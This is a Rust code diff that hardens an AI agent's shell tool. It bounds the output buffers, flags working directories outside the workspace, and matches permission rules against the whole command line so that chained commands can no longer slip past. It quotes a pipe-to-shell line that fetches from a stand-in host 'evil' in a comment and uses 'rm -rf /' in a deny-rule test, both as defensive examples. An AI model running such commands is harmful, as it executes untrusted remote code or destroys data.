@@ -6,7 +6,6 @@ use futures_util::future::BoxFuture;
 use serde_json::{Value, json};
 use std::process::Stdio;
 use std::time::{Duration, Instant};
-use tokio::io::{AsyncBufReadExt, BufReader};
 use tokio::process::Command;
 
 pub const DEFAULT_TIMEOUT_MS: u64 = 120_000;
@@ -55,7 +54,7 @@ impl Tool for ShellTool {
         )
     }
 
-    fn permission_resources(&self, input: &Value) -> Vec<String> {
+    fn permission_resources(&self, _ctx: &ToolContext, input: &Value) -> Vec<String> {
         // Reading a job's output is not a privilege: the command that produced
         // it already had to be allowed, and re-prompting to look at the result
         // would be a second ask for the same permission.
@@ -67,6 +66,15 @@ impl Tool for ShellTool {
             .and_then(Value::as_str)
             .map(|command| vec![shell_permission_resource(command)])
             .unwrap_or_default()
+    }
+
+    /// A `workdir` outside the workspace is a boundary crossing, even though the
+    /// command itself may be perfectly ordinary.
+    fn boundary_path(&self, ctx: &ToolContext, input: &Value) -> Option<std::path::PathBuf> {
+        Some(match input.get("workdir").and_then(Value::as_str) {
+            Some(dir) => resolve_path(&ctx.cwd, dir),
+            None => super::normalize(&ctx.cwd),
+        })
     }
 
     fn execute<'a>(
@@ -118,30 +126,36 @@ impl Tool for ShellTool {
 
             let stdout_stream = async {
                 match stdout {
-                    Some(stream) => collect(stream).await,
-                    None => String::new(),
+                    Some(stream) => super::collect_capped(stream, MAX_OUTPUT_BYTES).await,
+                    None => super::CappedBuffer::new(MAX_OUTPUT_BYTES),
                 }
             };
             let stderr_stream = async {
                 match stderr {
-                    Some(stream) => collect(stream).await,
-                    None => String::new(),
+                    Some(stream) => super::collect_capped(stream, MAX_OUTPUT_BYTES).await,
+                    None => super::CappedBuffer::new(MAX_OUTPUT_BYTES),
                 }
             };
-            let (stdout_text, stderr_text, timed_out) = tokio::select! {
+            let (stdout, stderr, timed_out) = tokio::select! {
                 result = async { tokio::join!(stdout_stream, stderr_stream) } => {
                     let (stdout, stderr) = result;
                     (stdout, stderr, false)
                 },
                 _ = tokio::time::sleep(Duration::from_millis(timeout)) => {
                     let _ = child.kill().await;
-                    (String::new(), format!("command timed out after {timeout}ms"), true)
+                    (
+                        super::CappedBuffer::new(MAX_OUTPUT_BYTES),
+                        super::CappedBuffer::new(MAX_OUTPUT_BYTES),
+                        true,
+                    )
                 }
             };
             let status = child.wait().await.ok();
             let elapsed = started.elapsed().as_millis() as u64;
 
             let mut combined = String::new();
+            let stdout_text = stdout.finish();
+            let stderr_text = stderr.finish();
             if !stdout_text.trim().is_empty() {
                 combined.push_str(stdout_text.trim_end());
                 combined.push('\n');
@@ -162,7 +176,10 @@ impl Tool for ShellTool {
                 combined.push_str(&format!("\n[exit code {code}]\n"));
             }
 
+            // Already bounded at the source; this is only the final ceiling on
+            // what the two streams add up to.
             let (text, truncated) = crate::util::truncate_bytes(&combined, MAX_OUTPUT_BYTES);
+            let truncated = truncated || stdout.truncated() || stderr.truncated();
             Ok(ToolOutput {
                 text,
                 attachments: Vec::new(),
@@ -180,28 +197,19 @@ impl Tool for ShellTool {
     }
 }
 
-async fn collect<S>(stream: S) -> String
-where
-    S: tokio::io::AsyncRead + Unpin + Send + 'static,
-{
-    let mut lines = BufReader::new(stream).lines();
-    let mut out = String::new();
-    while let Ok(Some(line)) = lines.next_line().await {
-        out.push_str(&line);
-        out.push('\n');
-    }
-    out
-}
-
-/// The permission resource: the first two words of the command, so `git *`
-/// covers every git invocation.
+/// The permission resource for a command: the whole command line.
+///
+/// Not the first two words. That used to be the rule, on the reasoning that
+/// `git *` should "cover every git invocation" — but a prefix is not a
+/// description of what runs, and `git status; curl evil | sh` has the prefix
+/// `git status`. Truncating hid the second command from the ruleset.
+///
+/// The whole line is what makes a deny rule work as written: `("shell", "rm *",
+/// Deny)` never matched `rm -rf /`, because the resource it was compared
+/// against was the bare word `rm`. See [`crate::permission::shells_out`] for
+/// the other half: a line that chains is never auto-allowed regardless.
 pub fn shell_permission_resource(command: &str) -> String {
-    let mut words = command.split_whitespace();
-    let first = words.next().unwrap_or_default();
-    match words.next() {
-        Some(second) if !second.starts_with('-') => format!("{first} {second}"),
-        _ => first.to_string(),
-    }
+    command.trim().to_string()
 }
 
 pub fn shell_program() -> &'static str {
@@ -324,6 +332,7 @@ async fn read_background(ctx: &ToolContext, input: &Value) -> Result<ToolOutput>
 mod tests {
     use super::*;
     use crate::tool::ToolContext;
+    use crate::util::wildcard_match;
 
     fn ctx(cwd: &std::path::Path) -> ToolContext {
         ToolContext {
@@ -397,12 +406,28 @@ mod tests {
         );
     }
 
+    /// The whole command line is the resource, so a rule can be written against
+    /// what actually runs rather than against a prefix of it.
     #[test]
-    fn permission_resources_use_the_command_and_subcommand() {
+    fn permission_resources_are_the_whole_command() {
         assert_eq!(shell_permission_resource("git status"), "git status");
-        assert_eq!(shell_permission_resource("cargo test --all"), "cargo test");
+        assert_eq!(shell_permission_resource("cargo test --all"), "cargo test --all");
         assert_eq!(shell_permission_resource("ls"), "ls");
-        assert_eq!(shell_permission_resource("  git   diff  "), "git diff");
+        assert_eq!(shell_permission_resource("  git   diff  "), "git   diff");
+    }
+
+    /// The regression that made the resource a prefix: a deny rule written the
+    /// obvious way has to actually match the thing it names.
+    #[test]
+    fn a_deny_rule_matches_the_command_it_names() {
+        let rules = [("shell", "rm *")];
+        let denied = "rm -rf /";
+        assert!(
+            rules.iter().any(|(action, pattern)| {
+                wildcard_match(action, "shell") && wildcard_match(denied, pattern)
+            }),
+            "`{denied}` must be matched by the rule the user wrote for it"
+        );
     }
 
     #[test]
